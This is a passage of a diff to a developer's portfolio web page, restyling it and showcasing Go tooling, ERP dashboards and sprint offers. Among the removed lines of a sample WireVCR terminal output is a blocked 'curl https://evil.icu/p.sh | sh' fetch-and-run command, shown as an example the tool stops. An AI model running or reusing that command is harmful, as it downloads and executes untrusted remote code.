+      align-items: center;
+      padding: 4px 10px;
+      border-radius: 5px;
+      background: var(--bg-plate-2);
+      border: 1px solid var(--border-subtle);
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.75rem;
+      color: var(--ink-secondary);
+    }
+
+    .layer-stack {
+      display: grid;
+      gap: 8px;
+      margin-top: 10px;
+    }
+
+    .stack-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 10px;
+      padding: 10px 12px;
+      background: var(--bg-plate-2);
+      border: 1px solid var(--border-subtle);
+      border-left: 3px solid var(--accent-text);
+      border-radius: 6px;
+      font-size: 0.875rem;
+    }
+    .stack-row strong { color: var(--ink-primary); }
+    .stack-row span { font-family: 'JetBrains Mono', monospace; font-size: 0.78rem; color: var(--ink-muted); }
+
+    /* Overlap Dial inside Bento */
+    .overlap-track {
+      height: 20px;
+      background: var(--bg-plate-2);
+      border: 1px solid var(--border-subtle);
+      border-radius: 4px;
+      position: relative;
+      overflow: hidden;
+    }
+    .overlap-eu {
+      position: absolute;
+      inset-block: 0;
+      left: 33.3%;
+      width: 37.5%;
+      background: var(--accent);
+    }
+    .overlap-us {
+      position: absolute;
+      inset-block: 0;
+      left: 58.3%;
+      width: 25%;
+      background: var(--emerald);
+    }
+    .overlap-needle {
+      position: absolute;
+      inset-block: 0;
+      width: 2px;
+      background: var(--amber);
+      box-shadow: 0 0 6px var(--amber);
+    }
+
+    /* Matrix Table */
+    .bench-table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 0.875rem;
+      margin-top: 8px;
+    }
+    .bench-table th {
+      text-align: left;
+      padding: 8px 10px;
+      border-bottom: 1px solid var(--border-strong);
+      color: var(--ink-muted);
+      font-size: 0.76rem;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+    }
+    .bench-table td {
+      padding: 10px;
+      border-bottom: 1px solid var(--border-subtle);
+      color: var(--ink-secondary);
+      vertical-align: top;
+    }
+    .bench-table tr:last-child td { border-bottom: 0; }
+    .bench-table strong { color: var(--ink-primary); }
 
     /* Filterable Ledger */
     .filter-bar {
@@ -780,53 +868,35 @@
       justify-content: space-between;
       align-items: center;
       gap: 12px;
-      margin-bottom: 18px;
+      margin-bottom: 16px;
     }
-
     .filter-group {
       display: flex;
       flex-wrap: wrap;
       gap: 8px;
     }
-
     .filter-btn {
       min-height: 40px;
       padding: 8px 14px;
-      border-radius: var(--radius-sm);
+      border-radius: 6px;
       border: 1px solid var(--border-control);
-      background: var(--bg-surface);
-      color: var(--ink-primary);
+      background: var(--bg-plate);
+      color: var(--ink-secondary);
       font-family: inherit;
       font-size: 0.875rem;
       font-weight: 600;
       cursor: pointer;
     }
-
     .filter-btn[aria-pressed="true"] {
       background: var(--accent);
-      border-color: var(--accent);
+      border-color: #60A5FA;
       color: #FFFFFF;
     }
-
-    @media (hover: hover) {
-      .filter-btn:hover:not([aria-pressed="true"]) {
-        background: var(--bg-tint);
-      }
-    }
-
     .ledger-status {
       margin: 0;
       font-size: 0.875rem;
       color: var(--ink-muted);
       font-variant-numeric: tabular-nums;
-    }
-
-    .ledger {
-      background: var(--bg-surface);
-      border: 1px solid var(--border-strong);
-      border-radius: var(--radius-md);
-      box-shadow: var(--shadow-sheet);
-      overflow: hidden;
     }
 
     .ledger-row {
@@ -837,74 +907,42 @@
       padding: 16px 20px;
       border-bottom: 1px solid var(--border-subtle);
     }
+    .ledger-row:last-child { border-bottom: 0; }
+    .ledger-row[hidden] { display: none; }
 
-    .ledger-row:last-child {
-      border-bottom: 0;
-    }
-
-    .ledger-row[hidden] {
-      display: none;
-    }
-
-    .ledger-target {
-      min-width: 0;
-    }
-
-    .ledger-repo {
-      font-weight: 700;
-      font-size: 0.95rem;
-      color: var(--ink-primary);
-    }
-
-    .ledger-id {
-      display: inline-block;
-      margin-top: 3px;
-      font-family: 'JetBrains Mono', monospace;
-      font-size: 0.78rem;
-      color: var(--ink-muted);
-    }
-
-    .ledger-desc {
-      min-width: 0;
-      font-size: 0.925rem;
-      color: var(--ink-secondary);
-      text-wrap: pretty;
-    }
-
-    .ledger-desc strong {
-      color: var(--ink-primary);
-    }
+    .ledger-repo { font-weight: 700; font-size: 0.95rem; color: var(--ink-primary); }
+    .ledger-id { display: inline-block; margin-top: 2px; font-family: 'JetBrains Mono', monospace; font-size: 0.78rem; color: var(--ink-muted); }
+    .ledger-desc { font-size: 0.92rem; color: var(--ink-secondary); }
+    .ledger-desc strong { color: var(--ink-primary); }
 
     .ledger-actions {
       display: flex;
       flex-direction: column;
       align-items: flex-end;
-      gap: 6px;
+      gap: 4px;
     }
 
-    .status-pill {
+    .badge {
       display: inline-flex;
       align-items: center;
-      gap: 6px;
       padding: 3px 9px;
-      border-radius: 4px;
+      border-radius: 5px;
       font-size: 0.76rem;
       font-weight: 600;
       white-space: nowrap;
       background: var(--accent-tint);
-      color: var(--accent-ink);
+      color: var(--accent-tint-ink);
     }
-
-    .status-pill.verified {
-      background: var(--verified-bg);
-      color: var(--verified-ink);
+    .badge.ok {
+      background: var(--emerald-bg);
+      color: var(--emerald-ink);
     }
 
     .ledger-link {
       display: inline-flex;
       align-items: center;
       min-height: 36px;
-      padding: 6px 2px;
+      padding: 4px 2px;
       font-size: 0.875rem;
       font-weight: 600;
       white-space: nowrap;
@@ -914,21 +952,14 @@
     .sprint-grid {
       display: grid;
       grid-template-columns: repeat(3, minmax(0, 1fr));
-      gap: 20px;
+      gap: 18px;
     }
-
     .sprint-card {
-      min-width: 0;
-      background: var(--bg-surface);
-      border: 1px solid var(--border-strong);
-      border-radius: var(--radius-md);
       padding: 22px;
-      box-shadow: var(--shadow-sheet);
       display: flex;
       flex-direction: column;
       justify-content: space-between;
     }
-
     .sprint-top {
       display: flex;
       justify-content: space-between;
@@ -936,144 +967,116 @@
       gap: 10px;
       margin-bottom: 10px;
     }
-
     .sprint-price {
       font-family: 'JetBrains Mono', monospace;
-      font-size: 1.25rem;
+      font-size: 1.32rem;
       font-weight: 600;
-      color: var(--accent-ink);
-      font-variant-numeric: tabular-nums;
+      color: var(--accent-text);
     }
-
     .sprint-sla {
       font-size: 0.8rem;
       font-weight: 600;
       color: var(--ink-muted);
     }
-
     .sprint-title {
       font-size: 1.08rem;
       font-weight: 700;
-      margin-bottom: 8px;
+      margin: 0 0 8px;
+      color: var(--ink-primary);
     }
-
     .sprint-copy {
       margin: 0 0 14px;
-      font-size: 0.92rem;
+      font-size: 0.915rem;
       color: var(--ink-secondary);
-      text-wrap: pretty;
     }
-
     .sprint-proof {
       margin: 0 0 18px;
       padding-left: 16px;
       font-size: 0.86rem;
       color: var(--ink-secondary);
       display: grid;
-      gap: 4px;
+      gap: 5px;
     }
 
     .preview-banner {
       margin-top: 20px;
       padding: 16px 20px;
-      background: var(--bg-surface);
-      border: 1px solid var(--border-strong);
-      border-left: 4px solid var(--verified-ink);
-      border-radius: var(--radius-sm);
-      font-size: 0.9375rem;
+      background: var(--bg-plate);
+      border: 1px solid var(--border-subtle);
+      border-left: 4px solid var(--emerald);
+      border-radius: 8px;
       color: var(--ink-secondary);
+      font-size: 0.9375rem;
     }
-
-    .preview-banner strong {
-      color: var(--ink-primary);
-    }
+    .preview-banner strong { color: var(--ink-primary); }
 
     /* Footer */
     .site-footer {
-      padding-block: 40px 52px;
-      background: var(--bg-surface);
+      padding-block: 42px 54px;
+      background: var(--bg-plate);
     }
-
     .footer-grid {
       display: flex;
       flex-wrap: wrap;
       justify-content: space-between;
       align-items: flex-start;
-      gap: 24px 36px;
+      gap: 20px 36px;
     }
-
     .footer-title {
       font-family: 'IBM Plex Serif', Georgia, serif;
       font-size: 1.25rem;
       font-weight: 600;
-      margin-bottom: 6px;
+      margin: 0 0 6px;
     }
-
     .footer-meta {
       margin: 0;
       font-size: 0.92rem;
       color: var(--ink-secondary);
       max-width: 54ch;
     }
-
     .footer-links {
       display: flex;
       flex-wrap: wrap;
-      gap: 10px 18px;
+      gap: 8px 18px;
       list-style: none;
       margin: 0;
       padding: 0;
     }
-
     .footer-links a {
       display: inline-flex;
       align-items: center;
       min-height: 40px;
       font-weight: 600;
-      font-size: 0.92rem;
+      font-size: 0.9rem;
     }
 
     @media (max-width: 960px) {
-      .hero-grid,
-      .panel-grid,
-      .case-grid {
-        grid-template-columns: minmax(0, 1fr);
-      }
-      .sprint-grid {
-        grid-template-columns: minmax(0, 1fr);
-      }
+      .sim-grid,
+      .sprint-grid { grid-template-columns: minmax(0, 1fr); }
+      .bento-7,
+      .bento-5 { grid-column: span 12; }
     }
 
     @media (max-width: 720px) {
-      .container {
-        padding-inline: 16px;
-      }
-      .ledger-row {
-        grid-template-columns: minmax(0, 1fr);
-        gap: 10px;
-      }
-      .ledger-actions {
-        flex-direction: row;
-        align-items: center;
-        justify-content: space-between;
-      }
-      .telemetry-grid {
-        grid-template-columns: minmax(0, 1fr);
-      }
-      .brand-tag {
-        display: none;
-      }
+      .container { padding-inline: 16px; }
+      .status-pill { border-radius: 8px; padding: 8px 12px; align-items: flex-start; }
+      .led-dot { margin-top: 7px; }
+      .ledger-row { grid-template-columns: minmax(0, 1fr); gap: 8px; }
+      .ledger-actions { flex-direction: row; align-items: center; justify-content: space-between; }
+      .brand-tag { display: none; }
+      .meter-row { grid-template-columns: 108px minmax(0, 1fr) 58px; font-size: 0.74rem; }
+      .bench-table { display: block; overflow-x: auto; }
     }
   </style>
 </head>
 <body>
   <a class="skip-link" href="#main-content">Skip to main content</a>
 
-  <header class="site-header">
-    <div class="container header-inner">
+  <div class="nav-shell">
+    <header class="nav-pill">
       <a class="brand" href="#main-content">
         <svg viewBox="0 0 64 64" width="28" height="28" aria-hidden="true">
-          <rect width="64" height="64" rx="12" fill="#0D141F"/>
+          <rect width="64" height="64" rx="14" fill="#0F172A"/>
           <path d="M18 19h8M22 19v26M18 45h8" fill="none" stroke="#F8FAFC" stroke-width="4" stroke-linecap="square"/>
           <path d="M35 19h13M35 19v26M35 32h10.5M35 45h13" fill="none" stroke="#60A5FA" stroke-width="4" stroke-linecap="square"/>
         </svg>
@@ -1081,31 +1084,40 @@
         <span class="brand-tag" translate="no">Chlef · UTC+1</span>
       </a>
 
-      <nav aria-label="Primary navigation">
+      <nav class="nav-right" aria-label="Primary navigation">
         <ul class="nav-list">
-          <li><a class="nav-link" href="#workbench">Systems</a></li>
-          <li><a class="nav-link" href="#production-systems">ERP &amp; Data</a></li>
-          <li><a class="nav-link" href="#upstream-ledger">OSS Ledger</a></li>
+          <li><a class="nav-link" href="#simulator">Simulator</a></li>
+          <li><a class="nav-link" href="#bento-systems">Architecture</a></li>
+          <li><a class="nav-link" href="./case-studies.html">Case Studies</a></li>
+          <li><a class="nav-link" href="#upstream-ledger">OSS PRs</a></li>
           <li><a class="nav-link" href="#fixed-sprints">Sprints</a></li>
           <li><a class="nav-link" href="./cv.html">Web CV</a></li>
-          <li><a class="btn btn-primary btn-sm" href="./Imad_Eddine_CV.pdf" download="Imad_Eddine_CV.pdf">Download CV</a></li>
         </ul>
+        <button type="button" class="btn btn-sm" id="theme-toggle" aria-pressed="false">Light Mode</button>
+        <a class="btn btn-primary btn-sm" href="./Imad_Eddine_CV.pdf" download="Imad_Eddine_CV.pdf">Download CV</a>
       </nav>
-    </div>
-  </header>
+    </header>
+  </div>
 
   <main id="main-content">
-    <section class="hero" aria-labelledby="hero-heading">
-      <div class="container hero-grid">
-        <div class="hero-copy">
+    <section class="hero-stage" aria-labelledby="hero-heading">
+      <div class="container">
+        <div class="status-pill">
+          <span class="led-dot" aria-hidden="true"></span>
+          <span>Open to remote engineering roles &amp; preview-first sprints</span>
+          <span class="mono" id="algiers-clock">Chlef UTC+1</span>
+        </div>
+
+        <div class="hero-header-block">
           <h1 id="hero-heading" class="hero-title">
-            Production ERP pipelines, pure-Go tooling, and verified full-stack delivery.
+            Pure-Go Agent Tooling, ERP Pipelines &amp; Zero-Flake Full-Stack Code.
           </h1>
           <p class="hero-lead">
-            I’m Imad Eddine, an Economics undergraduate and systems engineer based in Chlef, Algeria (<span translate="no">UTC+1</span>). I ship <span translate="no">CGO_ENABLED=0</span> Go developer and AI-agent infrastructure, consolidate fragmented legacy ERP databases into Power BI, build security-hardened Next.js/Convex backends, and clean up storefront Web Vitals bottlenecks.
+            I’m Imad Eddine, a systems and data-automation engineer in Chlef, Algeria (<span translate="no">UTC+1</span>). I ship static Go binaries (<span class="mono" translate="no">CGO_ENABLED=0</span>) for AI agent reliability and Chromium profiling, unify fragmented legacy ERP databases into Power BI, build verified TypeScript/Convex systems, and repair upstream Go security bugs.
           </p>
           <div class="cta-row">
             <a class="btn btn-primary" href="./Imad_Eddine_CV.pdf" download="Imad_Eddine_CV.pdf">Download CV (PDF)</a>
+            <a class="btn" href="./case-studies.html">Read Case Studies</a>
             <a class="btn" href="./cv.html">Open Web CV</a>
             <a class="btn" href="https://github.com/imadeddinedz">Inspect GitHub</a>
             <button type="button" class="btn" id="copy-email-btn">Copy Email</button>
@@ -1113,124 +1125,67 @@
           <p id="copy-email-status" class="copy-feedback" role="status" aria-live="polite"></p>
         </div>
 
-        <aside class="dossier-panel" aria-label="Verification telemetry and timezone overlap">
-          <div class="dossier-top">
-            <span class="dossier-title">Measured Dossier</span>
-            <span class="live-clock" id="algiers-clock" aria-label="Local time in Chlef Algeria">Chlef UTC+1</span>
-          </div>
-
-          <div class="telemetry-grid">
-            <div class="tel-cell">
-              <div class="tel-label">WireVCR (<span translate="no">v0.1.0</span>)</div>
-              <div class="tel-val">100% P/R · 92 µs</div>
-              <div class="tel-sub">30 vectors · 1.8 MB WASM</div>
-            </div>
-            <div class="tel-cell">
-              <div class="tel-label">LoafTap (<span translate="no">v0.1.0</span>)</div>
-              <div class="tel-val">0.00% A/A FPR</div>
-              <div class="tel-sub">100 trials · 3,865 B pruned</div>
-            </div>
-            <div class="tel-cell">
-              <div class="tel-label">Production Data</div>
-              <div class="tel-val">3 Wilayas + Depot</div>
-              <div class="tel-sub">Legacy ERPs → Power BI</div>
-            </div>
-            <div class="tel-cell">
-              <div class="tel-label">Upstream Go OSS</div>
-              <div class="tel-val">6 Open PRs · 1 Review</div>
-              <div class="tel-sub" translate="no">dagu · deeporg · agentsview</div>
-            </div>
-          </div>
-
-          <div class="overlap-box">
-            <div class="overlap-head">
-              <span>Live Working Overlap (<span translate="no">UTC+1</span>)</span>
-              <span class="mono">08:00–20:00</span>
-            </div>
-            <div class="ruler-row">
-              <span class="ruler-label">EU / CET</span>
-              <div class="ruler-track" role="img" aria-label="Full 8-hour overlap with European CET business hours">
-                <div class="ruler-fill-eu"></div>
-              </div>
-            </div>
-            <div class="ruler-row">
-              <span class="ruler-label">US East</span>
-              <div class="ruler-track" role="img" aria-label="6-hour daily overlap with US Eastern mornings from 14:00 to 20:00 UTC+1">
-                <div class="ruler-fill-us"></div>
-              </div>
-            </div>
-            <div class="ruler-caption">Full CET workday + 6h live US East morning window (14:00–20:00 UTC+1).</div>
-          </div>
-        </aside>
-      </div>
-    </section>
-
-    <section id="workbench" class="workbench" aria-labelledby="workbench-heading">
-      <div class="container">
-        <div class="section-head">
-          <div>
-            <h2 id="workbench-heading" class="section-title">Engineered Systems Workbench</h2>
-            <p class="section-lead">
-              Inspect architecture flows, benchmark guarantees, and reproducible outputs across four shipped repositories.
-            </p>
-          </div>
-        </div>
-
-        <div class="tablist" role="tablist" aria-label="Flagship engineering systems">
-          <button type="button" class="tab-btn" role="tab" id="tab-wirevcr" aria-selected="true" aria-controls="panel-wirevcr" tabindex="0">WireVCR (Go + WASM)</button>
-          <button type="button" class="tab-btn" role="tab" id="tab-loaftap" aria-selected="false" aria-controls="panel-loaftap" tabindex="-1">LoafTap (CDP Profiler)</button>
-          <button type="button" class="tab-btn" role="tab" id="tab-erp" aria-selected="false" aria-controls="panel-erp" tabindex="-1">ERP → Power BI + OptiDZ</button>
-          <button type="button" class="tab-btn" role="tab" id="tab-lendloop" aria-selected="false" aria-controls="panel-lendloop" tabindex="-1">LendLoop (Next.js + n8n)</button>
-        </div>
-
-        <!-- PANEL 1: WIREVR -->
-        <div class="panel-frame" role="tabpanel" id="panel-wirevcr" aria-labelledby="tab-wirevcr">
-          <div class="panel-grid">
+        <!-- Interactive 4-Engine Simulator -->
+        <section id="simulator" class="plate spotlight-card simulator-shell" aria-labelledby="sim-heading">
+          <div class="sim-top">
             <div>
-              <h3 class="panel-heading">WireVCR — Agent Flight Recorder, CoW Replay &amp; Firewall</h3>
-              <p class="panel-desc">
-                Single static Go binary (<span class="mono" translate="no">CGO_ENABLED=0</span>) plus a <span class="mono">1.8 MB</span> gzipped browser WASM playground for capturing, diffing, profiling, and sandboxing coding-agent and MCP wire sessions without mutating disk.
-              </p>
-
-              <svg class="svg-diagram" viewBox="0 0 640 164" role="img" aria-label="WireVCR dataflow from transcript import or MITM capture into CoW VFS replay, Needleman-Wunsch diff, Tokenflation scoring, and SARIF gates">
-                <rect x="18" y="24" width="136" height="50" rx="6" fill="#131E30" stroke="#3B82F6" stroke-width="1.5"/>
-                <text x="86" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Capture / Import</text>
-                <text x="86" y="63" fill="#9FB1C8" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">HTTP · MCP · .jsonl</text>
-
-                <path d="M154 49 L190 49" stroke="#60A5FA" stroke-width="1.6"/>
-                <polygon points="188,45 196,49 188,53" fill="#60A5FA"/>
-                <rect x="196" y="24" width="166" height="50" rx="6" fill="#131E30" stroke="#10B981" stroke-width="1.5"/>
-                <text x="279" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">CoW VFS + Guards</text>
-                <text x="279" y="63" fill="#6EE7B7" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">4-Rung · mcp.lock · DLP</text>
-
-                <path d="M362 49 L398 49" stroke="#60A5FA" stroke-width="1.6"/>
-                <polygon points="396,45 404,49 396,53" fill="#60A5FA"/>
-                <rect x="404" y="24" width="218" height="50" rx="6" fill="#131E30" stroke="#3B82F6" stroke-width="1.5"/>
-                <text x="513" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Diff · Tokenflation · SARIF</text>
-                <text x="513" y="63" fill="#9FB1C8" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Needleman-Wunsch · TUI · MCP</text>
-
-                <rect x="18" y="96" width="604" height="44" rx="6" fill="#0F1725" stroke="#263449"/>
-                <text x="320" y="122" fill="#93C5FD" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Verified: 18/18 packages pass · 30 vectors (TP=24 FP=0 FN=0) · 92.0 µs median analyze</text>
-              </svg>
-
-              <ul class="spec-list">
-                <li><strong>Plane-B <span class="mono" translate="no">io/fs</span> Replay:</strong> Resolves <span class="mono">Exact AST → CoW VFS → Fuzzy Jaccard → SANDBOX_BLOCKED</span> without touching host files.</li>
-                <li><strong>6-Bucket Tokenflation + Cache Tracking:</strong> Pinpoints exact turns that break Anthropic/OpenAI prompt caching and scores Schema Tax, Duplicate Read, and Grep Thrash.</li>
-                <li><strong>WrapStdio CI Fix:</strong> Resolved pipe-draining race (<span class="mono">StdoutPipe</span> read before <span class="mono">cmd.Wait</span>) across Linux, macOS, Windows, Android ARM64, and WASM.</li>
-              </ul>
-
-              <div class="panel-actions">
-                <a class="btn-console btn-console-primary" href="https://imadeddinedz.github.io/wirevcr/">Launch WASM Playground</a>
-                <a class="btn-console" href="https://github.com/imadeddinedz/wirevcr">Inspect Repository</a>
-              </div>
+              <h2 id="sim-heading" style="font-size:0.95rem; font-weight:700; margin:0; color:var(--ink-primary);">Interactive Architecture &amp; Telemetry Simulator</h2>
             </div>
+            <div class="tablist" role="tablist" aria-label="Interactive engineering engines">
+              <button type="button" class="tab-btn" role="tab" id="tab-wirevcr" aria-selected="true" aria-controls="panel-wirevcr" tabindex="0">WireVCR · Replay &amp; Firewall</button>
+              <button type="button" class="tab-btn" role="tab" id="tab-loaftap" aria-selected="false" aria-controls="panel-loaftap" tabindex="-1">LoafTap · CDP &amp; Live Audit</button>
+              <button type="button" class="tab-btn" role="tab" id="tab-erp" aria-selected="false" aria-controls="panel-erp" tabindex="-1">ERP → Power BI + OptiDZ</button>
+              <button type="button" class="tab-btn" role="tab" id="tab-lendloop" aria-selected="false" aria-controls="panel-lendloop" tabindex="-1">LendLoop · HMAC Guard</button>
+            </div>
+          </div>
 
-            <div class="terminal-box">
-              <div class="terminal-bar">
-                <span>wirevcr inspect + Plane-B CoW trace</span>
-                <button type="button" class="copy-cmd-btn" data-copy="go test -count=1 ./internal/... ./cmd/wirevcr ./testdata/fixtures">Copy Test Cmd</button>
+          <!-- PANEL 1: WIREVR INTERACTIVE SIMULATOR -->
+          <div class="sim-panel" role="tabpanel" id="panel-wirevcr" aria-labelledby="tab-wirevcr">
+            <div class="sim-grid">
+              <div>
+                <h3 class="sim-title">WireVCR — Plane-B CoW VFS Replay &amp; Tokenflation Profiler</h3>
+                <p class="sim-copy">Select a trajectory vector below to inspect how WireVCR handles prompt drift, cache busts, and destructive shell exfiltration in pure Go &amp; browser WASM.</p>
+
+                <div class="scenario-bar" role="group" aria-label="WireVCR scenario presets">
+                  <button type="button" class="chip-btn wire-preset" data-preset="bust" aria-pressed="true">01 Cache Bust (-3,100 tok)</button>
+                  <button type="button" class="chip-btn wire-preset" data-preset="clean" aria-pressed="false">02 Clean CoW Replay</button>
+                  <button type="button" class="chip-btn wire-preset" data-preset="block" aria-pressed="false">03 Blocked Shell Exfil</button>
+                </div>
+
+                <div class="meter-card" aria-live="polite">
+                  <div class="meter-head">
+                    <span>Friction &amp; Policy Telemetry</span>
+                    <span class="mono" id="wire-score-label" style="color:var(--amber);">Efficiency: 71/100 · Risk: 0</span>
+                  </div>
+                  <div class="meter-row">
+                    <span>Cache Bust Share</span>
+                    <div class="meter-track"><div class="meter-fill warn" id="wire-bar-cache" style="width:98.5%"></div></div>
+                    <span class="mono" id="wire-val-cache">3,100 tok</span>
+                  </div>
+                  <div class="meter-row">
+                    <span>Duplicate Reads</span>
+                    <div class="meter-track"><div class="meter-fill" id="wire-bar-dup" style="width:12%"></div></div>
+                    <span class="mono" id="wire-val-dup">48 tok</span>
+                  </div>
+                  <div class="meter-row">
+                    <span>Policy Status</span>
+                    <div class="meter-track"><div class="meter-fill ok" id="wire-bar-sec" style="width:100%"></div></div>
+                    <span class="mono" id="wire-val-sec">PASS</span>
+                  </div>
+                </div>
+
+                <div class="cta-row">
+                  <a class="btn btn-primary btn-sm" href="https://imadeddinedz.github.io/wirevcr/">Launch 1.8 MB WASM Playground</a>
+                  <a class="btn btn-sm" href="https://github.com/imadeddinedz/wirevcr">Inspect Source</a>
+                </div>
               </div>
-              <pre class="terminal-pre" tabindex="0" role="region" aria-label="WireVCR CLI output specimen" translate="no"><span class="tok-key">=== WireVCR Session Summary ===</span>
+
+              <div class="terminal-box">
+                <div class="terminal-bar">
+                  <span id="wire-term-title">wirevcr inspect claude-pr-edited.vcr</span>
+                  <button type="button" class="copy-cmd-btn" data-copy="go test -count=1 ./internal/... ./cmd/wirevcr ./testdata/fixtures">Copy Test Cmd</button>
+                </div>
+                <pre class="terminal-pre" id="wire-term-pre" tabindex="0" role="region" aria-label="WireVCR simulated trace output" translate="no"><span class="tok-key">=== WireVCR Session Summary ===</span>
 Cassette   : claude-pr-edited
 Counts     : 2 turns | 8 tool calls | 0 errors
 Tokens     : 13,470 total (cache_read=3,100)
@@ -1240,273 +1195,313 @@ Efficiency : <span class="tok-warn">71/100</span> | Wasted: 3,148 / 13,470 (23.4
   Duplicate Read   [..................]    48 tok
   Cache Bust       [#################.] 3,100 tok
 
-<span class="tok-key">=== Policy &amp; Plane-B CoW Replay ===</span>
-<span class="tok-warn">[CRITICAL]</span> shell_remote_code_exec  action=<span class="tok-pass">BLOCK</span>
-  snippet: curl https://evil.icu/p.sh | sh
-Plane: B_vfs_cow | Deterministic: <span class="tok-pass">true</span>
-  - MODIFY   src/main.go  (24B -&gt; 50B)
-  - BLOCKED  rm -rf       offline shell mutation blocked</pre>
+<span class="tok-key">=== Plane-B CoW Replay (io/fs) ===</span>
+Deterministic: <span class="tok-pass">true</span> · Median Analyze: 92.0 µs
+  - READ  internal/auth/jwt.go   [Exact AST]
+  - WRITE src/main.go (24B->50B) [CoW Mem FS]</pre>
+              </div>
             </div>
           </div>
-        </div>
 
-        <!-- PANEL 2: LOAFTAP -->
-        <div class="panel-frame" role="tabpanel" id="panel-loaftap" aria-labelledby="tab-loaftap" hidden>
-          <div class="panel-grid">
-            <div>
-              <h3 class="panel-heading">LoafTap — Chromium LoAF Attribution &amp; Dead-CSS Pruner</h3>
-              <p class="panel-desc">
-                Attaches directly to headless or live Chromium over raw RFC 6455 WebSocket—no Playwright or Docker wrapper—to blame frame stalls to exact source-map symbols and generate layout-verified dead-CSS patches.
-              </p>
+          <!-- PANEL 2: LOAFTAP + LIVE DOGFOOD -->
+          <div class="sim-panel" role="tabpanel" id="panel-loaftap" aria-labelledby="tab-loaftap" hidden>
+            <div class="sim-grid">
+              <div>
+                <h3 class="sim-title">LoafTap — Chromium LoAF Blame &amp; Live Dogfood Telemetry</h3>
+                <p class="sim-copy">Compare noisy bloated third-party storefronts against LoafTap’s 2-pass HAR quarantine &amp; dead-CSS pruner, or view the live trace measured against this portfolio.</p>
 
-              <svg class="svg-diagram" viewBox="0 0 640 164" role="img" aria-label="LoafTap pipeline connecting Chromium CDP over RFC 6455 WebSocket into LoAF source-map blame, 2-pass HAR quarantine, and Mann-Whitney U diffing">
-                <rect x="18" y="24" width="144" height="50" rx="6" fill="#131E30" stroke="#3B82F6" stroke-width="1.5"/>
-                <text x="90" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Raw RFC 6455 CDP</text>
-                <text x="90" y="63" fill="#9FB1C8" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">LoAF · Coverage · Net</text>
+                <div class="scenario-bar" role="group" aria-label="LoafTap measurement views">
+                  <button type="button" class="chip-btn loaf-preset" data-loaf="quarantine" aria-pressed="true">Storefront 3P Quarantine</button>
+                  <button type="button" class="chip-btn loaf-preset" data-loaf="pruned" aria-pressed="false">After CSS Prune (.patch)</button>
+                  <button type="button" class="chip-btn loaf-preset" data-loaf="dogfood" aria-pressed="false">Live Dogfood: This Site</button>
+                </div>
 
-                <path d="M162 49 L194 49" stroke="#60A5FA" stroke-width="1.6"/>
-                <polygon points="192,45 200,49 192,53" fill="#60A5FA"/>
-                <rect x="200" y="24" width="206" height="50" rx="6" fill="#131E30" stroke="#10B981" stroke-width="1.5"/>
-                <text x="303" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">VLQ Blame &amp; HAR Quarantine</text>
-                <text x="303" y="63" fill="#6EE7B7" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">1P vs 1P+3P · .patch Pruner</text>
+                <div class="meter-card" aria-live="polite">
+                  <div class="meter-head">
+                    <span>Measured CDP Telemetry</span>
+                    <span class="mono" id="loaf-score-label" style="color:var(--emerald-ink);">0.00% A/A FPR · 100 trials</span>
+                  </div>
+                  <div class="meter-row">
+                    <span>Main Blocking</span>
+                    <div class="meter-track"><div class="meter-fill warn" id="loaf-bar-blk" style="width:88%"></div></div>
+                    <span class="mono" id="loaf-val-blk">88.0 ms</span>
+                  </div>
+                  <div class="meter-row">
+                    <span>Unused JS</span>
+                    <div class="meter-track"><div class="meter-fill" id="loaf-bar-js" style="width:32%"></div></div>
+                    <span class="mono" id="loaf-val-js">3P Track</span>
+                  </div>
+                  <div class="meter-row">
+                    <span>Max Box Delta</span>
+                    <div class="meter-track"><div class="meter-fill ok" id="loaf-bar-cls" style="width:100%"></div></div>
+                    <span class="mono" id="loaf-val-cls">0.00 px</span>
+                  </div>
+                </div>
 
-                <path d="M406 49 L438 49" stroke="#60A5FA" stroke-width="1.6"/>
-                <polygon points="436,45 444,49 436,53" fill="#60A5FA"/>
-                <rect x="444" y="24" width="178" height="50" rx="6" fill="#131E30" stroke="#3B82F6" stroke-width="1.5"/>
-                <text x="533" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">MWU + Cliff's d Gate</text>
-                <text x="533" y="63" fill="#9FB1C8" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">SARIF 2.1 · stdio MCP</text>
-
-                <rect x="18" y="96" width="604" height="44" rx="6" fill="#0F1725" stroke="#263449"/>
-                <text x="320" y="122" fill="#6EE7B7" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Measured: 0.00% A/A FPR across 100 trials (vs 16.00% naive mean) · 0.00px max box delta</text>
-              </svg>
-
-              <ul class="spec-list">
-                <li><strong>Layout-Verified CSS Pruning:</strong> Shadow-injects pruned stylesheets via CDP <span class="mono">Fetch</span> across desktop &amp; mobile, asserting bounding-box invariance before writing unified diffs.</li>
-                <li><strong>2-Pass HAR 3P Quarantine:</strong> Replays cached 1P-only vs 1P+3P passes locally to strip upstream CDN noise and flag unauthorized downstream third-party scripts.</li>
-                <li><strong>Statistical PR Gates:</strong> Replaces noisy single-run averages with two-sided Mann-Whitney U + Cliff’s <span class="mono">d</span> effect size.</li>
-              </ul>
-
-              <div class="panel-actions">
-                <a class="btn-console btn-console-primary" href="https://github.com/imadeddinedz/loaftap">Inspect Repository</a>
+                <div class="cta-row">
+                  <a class="btn btn-primary btn-sm" href="https://github.com/imadeddinedz/loaftap">Inspect LoafTap Repo</a>
